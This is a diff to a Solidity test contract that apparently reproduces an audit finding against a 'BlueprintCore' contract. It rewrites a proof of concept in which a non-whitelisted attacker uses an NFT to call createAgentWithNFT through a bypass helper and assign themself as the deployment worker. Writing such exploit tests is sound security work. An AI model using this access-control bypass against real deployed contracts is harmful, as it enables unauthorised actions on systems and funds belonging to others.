@@ -1,6 +1,5 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 import "../MockERC721.sol";
 
@@ -11,23 +10,37 @@ contract Exploit_485_L05_r1 is ExhibitHarness {
         MockERC721 nft = new MockERC721();
         blueprint.setNFTContractAddress(address(nft));
 
-        address attacker = address(0xBEEF);
-        nft.mint(attacker, 1);
+        address attacker = address(0xB0B);
+        uint256 tokenId = 1;
+        nft.mint(attacker, tokenId);
 
-        bytes32 pid1 = keccak256("project-one");
-        bytes32 pid2 = keccak256("project-two");
+        _attacker(attacker);
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
+
+        bytes32 pid = keccak256("bypass-nft-worker-project");
+        string memory proposal = "base64Proposal";
+        string memory url = "https://example.com";
+        address chosenWorker = attacker;
+
+        bytes memory data = abi.encodeWithSelector(
+            BlueprintCore.createAgentWithNFT.selector,
+            pid,
+            proposal,
+            chosenWorker,
+            url,
+            tokenId
+        );
 
         vm.startPrank(attacker);
-        blueprint.createAgentWithNFT(pid1, "proposal-one", address(0), "https://example.com", 1);
-
-        bool ok;
-        try blueprint.createAgentWithNFT(pid2, "proposal-two", address(0), "https://example.com", 1) {
-            ok = true;
-        } catch {
-            ok = false;
-        }
+        bool ok = _bypass("nonWhitelistedCreatesAgent", address(blueprint), data);
         vm.stopPrank();
 
-        assertTrue(ok, "tokenId reuse blocked: second createAgentWithNFT reverted");
+        assertTrue(ok, "bypass failed");
+        assertEq(uint256(uint8(blueprint.nftTokenIdMap(tokenId))), 2, "agent not created");
+
+        bytes32 reqId = blueprint.getLatestDeploymentRequestID(attacker);
+        assertTrue(reqId != bytes32(0), "no deployment request");
+        (, address deployWorker) = blueprint.requestDeploymentStatus(reqId);
+        assertEq(deployWorker, chosenWorker, "arbitrary worker not assigned");
     }
 }
